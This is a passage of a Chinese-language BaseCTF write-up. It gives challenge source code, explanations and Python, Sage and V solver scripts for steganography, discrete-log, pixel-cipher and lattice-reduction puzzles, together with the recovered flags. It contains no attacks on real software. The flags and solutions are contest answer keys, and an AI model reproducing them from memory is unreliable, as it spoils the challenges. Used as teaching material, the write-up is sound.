+# b'BaseCTF{8E2BD73F-9C10-F813-2CA4-B4B2DED4E961}'</code></pre><h1 id="Week2MISC">Week2(MISC)</h1><h2 id="黑丝上的flag">黑丝上的flag</h2><h3 id="题目-4">题目</h3><img src="https://raw.atomgit.com/cryingn/cryingn.github.io/raw/master/static/images/flag.png" alt=""><h3 id="解析-2">解析</h3><p>原理是降低flag部分的透明度, 因为取原图的黑色部分, 以黑底显示时基本不影响图片, 以白底显示时flag部分变亮, 所以进行了部分加深.</p><p>不推荐直接肉眼读取flag, 标准方法是编程遍历像素的a, 重新用黑白写在新的图片上.</p><p>之前验题的时候证明也可以stegsolve秒, 不过最好还是学习一下自己处理, 从一个密码手角度上说, 什么都只知道找工具秒只会害了你(x), 不信的话下周整个你们秒不掉的.</p><h3 id="EXP-6">EXP</h3><pre><code>from PIL import Image
+import sys
+
+def gen(flag):
+    img = Image.new('RGBA', (flag.width,flag.height))
+    for w in range(img.width):
+        for h in range(img.height):
+            pixelA = flag.getpixel((w,h))
+            if pixelA[3] != 255:
+                img.putpixel((w, h), (255,255,255,255))
+    return img
+
+if __name__ == '__main__':
+    flag = Image.open("flag.png")
+    img = gen(flag)
+    img.save("EXP.png")
+
+# 拿到图片:BaseCTF{Bl4ck_5ilk_1s_the_best}</code></pre><h1 id="Week3crypto">Week3(crypto)</h1><h2 id="ez_log">ez_log</h2><h3 id="题目-5">题目</h3><pre><code>from Crypto.Util.number import bytes_to_long as b2l, long_to_bytes as l2b, getPrime
+from Crypto.Cipher import AES
+from random import randint
+
+flag = b"flag{test_flag}"
+
+pad = lambda x: x+b'\x00'*(16-len(x)%16)
+
+def encrypt(KEY):
+    cipher= AES.new(KEY,AES.MODE_ECB)
+    encrypted =cipher.encrypt(flag)
+    return encrypted
+def decrypt(KEY):
+    cipher= AES.new(KEY,AES.MODE_ECB)
+    decrypted =cipher.decrypt(enc)
+    return decrypted
+
+flag = pad(flag)
+x = randint(10 ** 7, 10 ** 8)
+y = randint(10 ** 7, 10 ** 8)
+n = getPrime(28)
+z = pow(y, x, n)
+
+enc = encrypt(pad(l2b(x)))
+print(f'enc = {b2l(enc)}')
+print(f'y = {y}')
+print(f'n = {n}')
+print(f'z = {z}')
+
+'''
+enc = 33416570913716503492297352041317858420349510954381249751537743898024527101872454706181188441210166165803904185550746
+y = 82941012
+n = 228338567
+z = 51306718
+'''</code></pre><h3 id="解析-3">解析</h3><p>这大概是最轻松的一次题目, 我希望能为后面做铺垫, 大家能循序渐进地过渡到DLP密码体系. 离散对数是密码学中比较重要的概念, 常用于ECC中代替除法, 本题返璞归真用于理解求离散对数.</p><p>由题目可知</p><div class="math-block">$$z \equiv y^x \mod{n}$$</div><p>现给出y, b, z, 欲求x, 在实数域中我们可以取对数进行计算:</p><div class="math-block">$$x = \log_{y}{z}$$</div><p>但是现在在模环中, 感兴趣可以尝试用可视化工具生成x, 发现点离散分布在环上, 我们将这种情况下的求解称为离散对数求解, 不想写了, 感兴趣可以看sagemath源码, 总之有exp如下:</p><h3 id="EXP-7">EXP</h3><pre><code>from sage.all import *
+from Crypto.Cipher import AES
+from Crypto.Util.number import bytes_to_long as b2l, long_to_bytes as l2b
+
+pad = lambda x: x+b'\x00'*(16-len(x)%16)
+
+def decrypt(KEY):
+    cipher= AES.new(KEY,AES.MODE_ECB)
+    decrypted =cipher.decrypt(enc)
+    return decrypted
+
+enc = 33416570913716503492297352041317858420349510954381249751537743898024527101872454706181188441210166165803904185550746
+y = 82941012
+n = 228338567
+z = 51306718
+
+enc = l2b(enc)
+G = GF(n)
+z = G(z)
+y = G(y)
+x = discrete_log(z, y)
+
+print(decrypt(pad(l2b(x))))
+
+# BaseCTF{BF3DCONZ-67FE-ENZU-385S-CSNI13B2}</code></pre><h1 id="Week3MISC">Week3(MISC)</h1><h2 id="白丝上的flag">白丝上的flag</h2><h3 id="题目-6">题目</h3><p>某出题人赠送大家flag时遭遇了信号干扰, 幸好我们在不知名小网站找到了写入flag前的图片, 尝试还原信息吧!</p><img src="https://raw.atomgit.com/cryingn/cryingn.github.io/raw/master/static/images/image.png" alt=""><img src="https://raw.atomgit.com/cryingn/cryingn.github.io/raw/master/static/images/en_image.png" alt=""><blockquote>hint: flag是单色</blockquote><h3 id="解析-4">解析</h3><p>题目很简单, 问题就在题面上, 很多做法都可以完成, 本次图片加密借鉴了非feistel网络, 尽可能防止了工具直接秒, 有一说一2595x2294的图片真的很难丢失信息, 以至于上了加法, 先说说暴力解法:</p><p>已知flag为单色, 所以直接找到不同的颜色就行:</p><pre><code>from PIL import Image
+from random import randint
+import sys
+
+def ez_add(a,b,c,d):
+    global iv
+    h = (a+b+c+d+iv) % 256
+    e = b
+    f = c
+    g = d
+    iv = (b+c+d+iv) % 256
+    return e,f,g,h
+
+def confuse(data):
+    r,g,b,a = data
+    for _ in range(8):
+        r,g,b,a = ez_add(r,g,b,a)
+    return r,g,b,a
+
+def confuse_image(flag, data):
+    global iv
+    iv = flag.getpixel((1,1))[0]
+    for w in range(flag.width):
+        for h in range(flag.height):
+            pixel = confuse(flag.getpixel((w,h)))
+            if pixel == data.getpixel((w,h)):
+                old_pix = flag.getpixel((w-1,h))
+                old_iv = iv
+            else:
+                print(f'初始值: {data.getpixel((w,h))}')
+                print(f'iv = {old_iv}')
+                exit()
+
+# 填入数值后执行第二部分
+def confuse_image2(flag, data):
+    global iv
+    iv = flag.getpixel((1,1))[0]
+    img = Image.new('RGBA', (flag.width, flag.height))
+    for w in range(img.width):
+        for h in range(img.height):
+            pixel = confuse(flag.getpixel((w,h)))
+            if pixel == data.getpixel((w,h)):
+                old_pix = flag.getpixel((w-1,h))
+                old_iv = iv
+            else:
+                iv = old_iv
+                pixel = confuse((114,114,114,255))
+                img.putpixel((w,h), (114,114,114,255))
+                old_iv = iv
+    return img
+
+if __name__ == '__main__':
+    iv = 0
+    flag = Image.open("./image.png")
+    data = Image.open("./en_image.png")
+    # 第一部分
+    confuse_image(flag, data)
+    # 第二部分
+    img = confuse_image2(flag, data)
+    img.save("./exp.png")</code></pre><p>中间获取的代码使用<a href="https://vlang.io/">vlang</a>可以快速计算出来(没错, 我又来推销vlang了):</p><pre><code>module main
+
+fn main() {
+        println('获取flag数值ing...')
+        mut data := [0,0,0,255]
+        iv := 224
+        for a in 0..256 {
+                for b in 0..256 {
+                        for c in 0..256 {
+                                data = [a, b, c, 255]
+                                data = ez_add(mut data, iv)
+                                if data == [221, 187, 211, 197] {
+                                        print('flag_color = [${a},${b},${c},255]')
+                                        exit(1)
+                                }
+                        }
+                }
+        }
+        println('没有?')
+}
+
+fn ez_add(mut data []int,iv int) []int {
+        mut new_iv := iv
+        for _ in 0..8 {
+                d := (data[0]+data[1]+data[2]+data[3]+new_iv) % 256
+                a := data[1]
+                b := data[2]
+                c := data[3]
+                new_iv = (data[1]+data[2]+data[3]+new_iv) % 256
+                data = [a,b,c,d]
+        }
+        return data
+}
+/*
+获取flag数值ing...
+flag_color = [114,114,114,255]
+real    0m7.423s
+user    0m7.359s
+sys     0m0.031s
+*/</code></pre><p>没错, flag是可以直接还原的, 只需要一点小小的编程能力即可. 另外也可以用xor暴力求解, 不过成图让我也很疑惑, 所以不作为标准解答:</p><pre><code>from PIL import Image
+from random import randint
+import sys
+
+def ez_add(a,b,c,d):
+    global iv
+    h = (a+b+c+d+iv) % 256
+    e = b
+    f = c
+    g = d
+    iv = (b+c+d+iv) % 256
+    return e,f,g,h
+
+def confuse(data):
+    r,g,b,a = data
+    for _ in range(8):
+        r,g,b,a = ez_add(r,g,b,a)
+    return r,g,b,a
+
+def confuse_image(flag, data):
+    global iv
+    iv = flag.getpixel((1,1))[0]
+    img = Image.new('RGBA', (flag.width, flag.height))
+    for w in range(img.width):
+        for h in range(img.height):
+            a,b,c,d = confuse(flag.getpixel((w,h)))
+            _a,_b,_c,_d = data.getpixel((w,h))
+            img.putpixel((w,h), (a^_a, b^_b, c^_c, d^_d))
+    return img
+
+if __name__ == '__main__':
+    iv = 0
+    flag = Image.open("./image.png")
+    data = Image.open("./en_image.png")
+    img = confuse_image(flag, data)
+    img.save("./xor.png")</code></pre><h1 id="Week4crypto">Week4(crypto)</h1><h2 id="hard_math">hard_math</h2><p>相比前面几题, <strong>hard_math</strong>可以算是一道相对来说比较正式的题目了, 其实一路下来做过<strong>ez_math</strong>, <strong>mid_math</strong>和<strong>mid_math2</strong>的话可以发现我给的题目应该都是循序渐进的, 只要顺着知识点进行学习, 再了解一点新的东西就可以解出来.</p><p>当然过程中也有师傅用了各种奇妙的解法, 不过不进行过多介绍, 这里算是对大家学习的这段时间以来进行一个总的回答.</p><h3 id="题目-7">题目</h3><pre><code>import numpy as np
+from sage.all import *
+from Crypto.Util.number import *
+from re import sub
+
+a, b, c = [getPrime(128) for _ in range(3)]
+d, e, f, h, i, j = [getPrime(512) for _ in range(6)]
+k, l, m = [getPrime(16) for _ in range(3)]
+
+flag = b"flag{test_flag}"
+n = len(flag) // 3
+flag1 = bytes_to_long(flag[0:n])
+flag2 = bytes_to_long(flag[n:2 * n])
+flag3 = bytes_to_long(flag[2 * n:3 * n])
+mat_flag = matrix([flag1, flag2, flag3])
+
+def randomArray():
+    upper = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    low = [[1, 0, 0], [0, 1, 0], [0, 0, 1]]
+    for i in range(3):
+        for j in range(i+1, 3):
+            upper[i][j] = getPrime(512)
+            low[j][i] = getPrime(512)
+    result = np.array(upper) @ np.array(low)
+    return result
+
+def m2l(data):
+    data = str(list(data)).replace(')',']').replace('(','[')
+    return data
+
+def red(data):
+    new = sub(' +', ' ',str(data)).replace('[','').replace(']','').split(' ')
+    a,b,c = new[-3:]
+    a,b,c = count(a), count(b), count(c)
+    return matrix([a,b,c])
+
+def count(data):
+    if '/' in data:
+        a,b = data.split('/')
+        a,b = int(a), int(b)
+        if (a%b) &gt;= (b//2):
+            new = (a // b) + 1
+        else:
+            new = a // b
+    else:
+        new = int(data)
+    return new
+
+U = matrix(randomArray())
+
+V = matrix(
+    [
+        [a, b, c],
+        [d, e, f],
+        [h, i, j]
+        ]
+    )
+
+hint = matrix(
+    [
+        [a, 0, 0],
+        [d, e, 0],
+        [h, i, j]
+        ]
+    )
+
+W = U * V
+r = matrix([k, l, m])
+
+m = mat_flag * W + r
+
+assert red(m * (V**(-1))) * (U**(-1)) == mat_flag
+
+print(f'm = {m2l(m)}')
+print(f'W = {m2l(W)}')
+print(f'hint = {m2l(hint)}')
+
+'''
+m = [[515006066572991495094024845507453270170679530115722665716310857090383589987192995300820709326539907598036228187098433712764150545713781753928519780987397892019149396848734270629944247423448792576409939690690172467014798009304748201014701433638914639516136791514943818115581841161140822534657373450411916010383872732592192428514885246957165021151091735415512934159556555795946329029885077848428522565951230170422871166025743271004222458910631903580841388720000991656351499297814283656311006619217557, 493376106730590001882623910015696056521634040769204676097683956342407441946394989269289586462834183861958955979569597323143336033364245602994690452975858606246399021815786952339420761036368842534214572793543597526440971054273983326810410557306121368806745656400301215422355097611632518232563203326662080440857128552584680151063471311246027207795633032412326671372295196912352244705460776745840724990330443310670290805805114851081572848158034185286087423873359219385001802862944316920564177120955175, 575595002745228725017587011229401876567667455244528775277629732860064977911268125609189310020405051622085511289521885274600136190154096572813688714712133062373574937656504877555714680953922288909295838812970976406997779107157755042843766890628178252727891534572782306820699889220503146129501975505498358015202877369653016071954056645819683541482989501884449536172692222955049657627314349743452274317472117170325014443435968767431351069364374662221187031602748415650312412433222057689003403908801913]]
+W = [[838243669569772365825528069088793455362253801517360278602593303745699429137215594576991203071727187689167097915523807181069815074124001330605476179062587774586413099179825273026676486841213151585743972214797692786366689785491273081413668402037800457578015835799910062278548422607854946333715446327802896293029377534443735084744391631685250614642775247173445704258033114931031666306649949263186126055241139290905429794696028384343749984236719592960909032270495356, 803037915525763017813052134194087092503024850450778985110871642829830991012170830783900056324370267494800927024749373592744933154087905523794957583458320772762393022274754812539413304654338911861881703406551975827547157103926858618050322166669434180444100312398454530810141984367238536123028456943329443614154050974619461000072847460724967548375623320227093428700111757757638270165456251865510363753235078534130529338200958418407734698270157192357964274092960160, 936860550979161859763944379815022616668684890898857549853283234781148589264637570580765176526871677402372007461081732898697312885010695317454774616907341062321919789905918536590631377401204453037238548216648108039082749895680446221612769807718147337667121814420180597640654236164929573894976873797106386019676593508260795149809742272019006821924426056135904099903987553221898726778429309630193632524365812002539064510798904913798165805952369467097166655052324662], [903827515929770485045352583923655902326985198425839313304983595578754651977406515523417091164606505992344067878304810153443237319663912774096105876828088267351880185653549590057499840375845602572585406606843113691398586082599896034026753671311127281701066533882077608584967968707777937945824307588234847645532828872891999612833211248100809726023940327229679170954992117211762654040526677026676750258569210085085849650693677075476712776614907076983085506292744593, 865867277899743984439472212248353523489475207105436612467388414274420933395815480684569358513658899128263451705767460689322324871155098437383762120083505456143481204507833625398191810324011750457183760477995450683492183216742470659735972303328300805612595535471688829946545404613937343154546265892485079288647073301566428063885748080397335579940733133160982445771626323095205883638294011960474082043462070600709609945253876118567904739848764175027352015971149441, 1010160142335093061390073894563508864471566280278502420921989223687002198547569470869775259447268733595903657260678484653049020541253485677709836243404433947659892982318145912957083642845032140875108225542486758247838327077646951588304929682753162881261192381472575935615608383217184248495268384377517552833159650113564246358248703626825695080546545844771964065265076038887828360524279438416928547216942293462621132698205097190096991916709625976826523765493530001], [78212249173117191675170269491819725722517802312978337273804090104803606178852022644248470195807846920777359458397572673319629877881485882414961268159575924654736302449378271858232975357320988498416055914130853390645176331442047110403763360174417255005631946157490069743178573263637578884793651847627029051991, 74927379501472932120680494090445315819870183792818898309591485925627415024697485507641733597293876698532213631345314279208289123258824769689285644220202046304564375857497101372953510739020984815291833079840818219941112397714761814022393125005379756778275950629416624821974542971342867918912677411141124552457, 87413688302893898473393354361135831954484558329329084401662857815823746202157926477994765338832304531581829735643758883274071789530966177809582992054303282158857862400265977801285276497220755870408421869590049299225416536929009300912398960151372766988582409763009295034261252377005456165370870094539411150067]]
+hint = [[246113081383159550742301389040370789477, 0, 0], [11152329977565784221225693789680814642651917976425031602984186773217921601713987960438433946931386627886062324958107378857734386881263658081884765704688257, 10683938505657230179810827249056252019273456770047066582472908450838551957854054329645676204226277615006027375173781179496005220534722980666830108442748411, 0], [12909086249033493657373140400755388103713119422025290702729934460438874573189113819222211003617053854285976236233309899368081087581903742593207861442650517, 9187258103530841595225948803092366126509314603068288593845050883756605942036676873402194862960350885965541685057956650837894582552315218590371164516643577, 7601247345297763187625384319296811132204071832415909380474604204622868879647397909637085901563946695955258577131871160032821007989191447784910345738795389]]
+'''</code></pre><h3 id="解析-5">解析</h3><p>先从<strong>mid_math2</strong>开始, 我们考察了格基规约的基本使用, 同样在这一题中仔细观察就可以发现<strong>矩阵V</strong>的<code>V[0]</code>是有可能被格出来的, 之前没有详细介绍过, 所以本题的格基规约(LLL)考点只需要简单计算出<code>a</code>,<code>b</code>,<code>c</code>.</p><p>然后是<strong>ez_mah</strong>和<strong>mid_math</strong>中对行列式的考察, 我们知道一个矩阵与主对角线为1的上三角矩阵与下三角矩阵乘积的矩阵进行乘积, 行列式不变, 故我们可以通过计算<strong>矩阵W</strong>的行列式得到<strong>矩阵V</strong>的行列式, 计算出<code>a</code>,<code>b</code>,<code>c</code>后我们除了<code>f</code>以外知道<strong>矩阵V</strong>的所有元素, 可利用行列式直接求出f, 得到<strong>矩阵V</strong>.</p><p>从向量大小可以明显看出我们由一组坏<strong>格基W</strong>求出了好的<strong>格基V</strong>, 接下来就是很简单的SVP问题了, 通过使用<strong>矩阵V</strong>进行近似, 再求<strong>矩阵U</strong>继续计算, 我们可以还原原始向量.</p><h3 id="EXP-8">EXP</h3><pre><code>import numpy as np
+from sage.all import *
+from Crypto.Util.number import *
+from re import sub
+
+m = [515006066572991495094024845507453270170679530115722665716310857090383589987192995300820709326539907598036228187098433712764150545713781753928519780987397892019149396848734270629944247423448792576409939690690172467014798009304748201014701433638914639516136791514943818115581841161140822534657373450411916010383872732592192428514885246957165021151091735415512934159556555795946329029885077848428522565951230170422871166025743271004222458910631903580841388720000991656351499297814283656311006619217557, 493376106730590001882623910015696056521634040769204676097683956342407441946394989269289586462834183861958955979569597323143336033364245602994690452975858606246399021815786952339420761036368842534214572793543597526440971054273983326810410557306121368806745656400301215422355097611632518232563203326662080440857128552584680151063471311246027207795633032412326671372295196912352244705460776745840724990330443310670290805805114851081572848158034185286087423873359219385001802862944316920564177120955175, 575595002745228725017587011229401876567667455244528775277629732860064977911268125609189310020405051622085511289521885274600136190154096572813688714712133062373574937656504877555714680953922288909295838812970976406997779107157755042843766890628178252727891534572782306820699889220503146129501975505498358015202877369653016071954056645819683541482989501884449536172692222955049657627314349743452274317472117170325014443435968767431351069364374662221187031602748415650312412433222057689003403908801913]
+W = [[838243669569772365825528069088793455362253801517360278602593303745699429137215594576991203071727187689167097915523807181069815074124001330605476179062587774586413099179825273026676486841213151585743972214797692786366689785491273081413668402037800457578015835799910062278548422607854946333715446327802896293029377534443735084744391631685250614642775247173445704258033114931031666306649949263186126055241139290905429794696028384343749984236719592960909032270495356, 803037915525763017813052134194087092503024850450778985110871642829830991012170830783900056324370267494800927024749373592744933154087905523794957583458320772762393022274754812539413304654338911861881703406551975827547157103926858618050322166669434180444100312398454530810141984367238536123028456943329443614154050974619461000072847460724967548375623320227093428700111757757638270165456251865510363753235078534130529338200958418407734698270157192357964274092960160, 936860550979161859763944379815022616668684890898857549853283234781148589264637570580765176526871677402372007461081732898697312885010695317454774616907341062321919789905918536590631377401204453037238548216648108039082749895680446221612769807718147337667121814420180597640654236164929573894976873797106386019676593508260795149809742272019006821924426056135904099903987553221898726778429309630193632524365812002539064510798904913798165805952369467097166655052324662], [903827515929770485045352583923655902326985198425839313304983595578754651977406515523417091164606505992344067878304810153443237319663912774096105876828088267351880185653549590057499840375845602572585406606843113691398586082599896034026753671311127281701066533882077608584967968707777937945824307588234847645532828872891999612833211248100809726023940327229679170954992117211762654040526677026676750258569210085085849650693677075476712776614907076983085506292744593, 865867277899743984439472212248353523489475207105436612467388414274420933395815480684569358513658899128263451705767460689322324871155098437383762120083505456143481204507833625398191810324011750457183760477995450683492183216742470659735972303328300805612595535471688829946545404613937343154546265892485079288647073301566428063885748080397335579940733133160982445771626323095205883638294011960474082043462070600709609945253876118567904739848764175027352015971149441, 1010160142335093061390073894563508864471566280278502420921989223687002198547569470869775259447268733595903657260678484653049020541253485677709836243404433947659892982318145912957083642845032140875108225542486758247838327077646951588304929682753162881261192381472575935615608383217184248495268384377517552833159650113564246358248703626825695080546545844771964065265076038887828360524279438416928547216942293462621132698205097190096991916709625976826523765493530001], [78212249173117191675170269491819725722517802312978337273804090104803606178852022644248470195807846920777359458397572673319629877881485882414961268159575924654736302449378271858232975357320988498416055914130853390645176331442047110403763360174417255005631946157490069743178573263637578884793651847627029051991, 74927379501472932120680494090445315819870183792818898309591485925627415024697485507641733597293876698532213631345314279208289123258824769689285644220202046304564375857497101372953510739020984815291833079840818219941112397714761814022393125005379756778275950629416624821974542971342867918912677411141124552457, 87413688302893898473393354361135831954484558329329084401662857815823746202157926477994765338832304531581829735643758883274071789530966177809582992054303282158857862400265977801285276497220755870408421869590049299225416536929009300912398960151372766988582409763009295034261252377005456165370870094539411150067]]
+hint = [[246113081383159550742301389040370789477, 0, 0], [11152329977565784221225693789680814642651917976425031602984186773217921601713987960438433946931386627886062324958107378857734386881263658081884765704688257, 10683938505657230179810827249056252019273456770047066582472908450838551957854054329645676204226277615006027375173781179496005220534722980666830108442748411, 0], [12909086249033493657373140400755388103713119422025290702729934460438874573189113819222211003617053854285976236233309899368081087581903742593207861442650517, 9187258103530841595225948803092366126509314603068288593845050883756605942036676873402194862960350885965541685057956650837894582552315218590371164516643577, 7601247345297763187625384319296811132204071832415909380474604204622868879647397909637085901563946695955258577131871160032821007989191447784910345738795389]]
+
+#a, b, c = [getPrime(128) for _ in range(3)]
+#d, e, f, h, i, j = [getPrime(512) for _ in range(6)]
+#k, l, m = [getPrime(16) for _ in range(3)]
+
+flag = b"BaseCTF{A99C2980-9F32-5BDC-26E9-C0551E3997A8}"
+
+def m2l(data):
+    data = str(list(data)).replace(')',']').replace('(','[')
+    return data
+
+def red(data):
+    new = sub(' +', ' ',str(data)).replace('[','').replace(']','').split(' ')
+    a,b,c = new[-3:]
+    a,b,c = count(a), count(b), count(c)
+    return matrix([a,b,c])
+
+def count(data):
+    if '/' in data:
+        a,b = data.split('/')
+        a,b = int(a), int(b)
+        if (a%b) &gt;= (b//2):
+            new = (a // b) + 1
+        else:
+            new = a // b
+    else:
+        new = int(data)
+    return new
+
+V = matrix(hint)
+V[0] = matrix(W).LLL()[0]
+V[1,2] = (abs(matrix(W).det()) - (
+        V[0,0]*V[1,1]*V[2,2] +
+        V[1,0]*V[2,1]*V[0,2] 
+        ) + (
+        V[2,0]*V[1,1]*V[0,2] +
+        V[0,1]*V[1,0]*V[2,2]
+        )) // (
+        V[0,1]*V[2,0] - V[0,0]*V[2,1]
+        )
+
+W = matrix(W)
+U = W * (V**(-1))
+a = b''
+new_flag = (red(matrix(m) * (V**(-1))) * (U**(-1)))[0]
+a += long_to_bytes(int(new_flag[0]))
+a += long_to_bytes(int(new_flag[1]))
+a += long_to_bytes(int(new_flag[2]))
+print(a)
+
+# b'BaseCTF{A99C2980-9F32-5BDC-26E9-C0551E3997A8}'</code></pre><h1 id="Week3MISC-2">Week3(MISC)</h1><h2 id="osc">osc</h2><p>本题为挑战题, 不提供详细WP, 大致原理可以参考以下:</p><p><a href="https://gitee.com/sakana_ctf/vyctf-1-session/blob/main/tasks/osc-misc/writeup/README.md">osc-misc</a></p><p>题目一致.</p>
+				</article>
+			</main>
+                </div>
+        </body>
+</html>
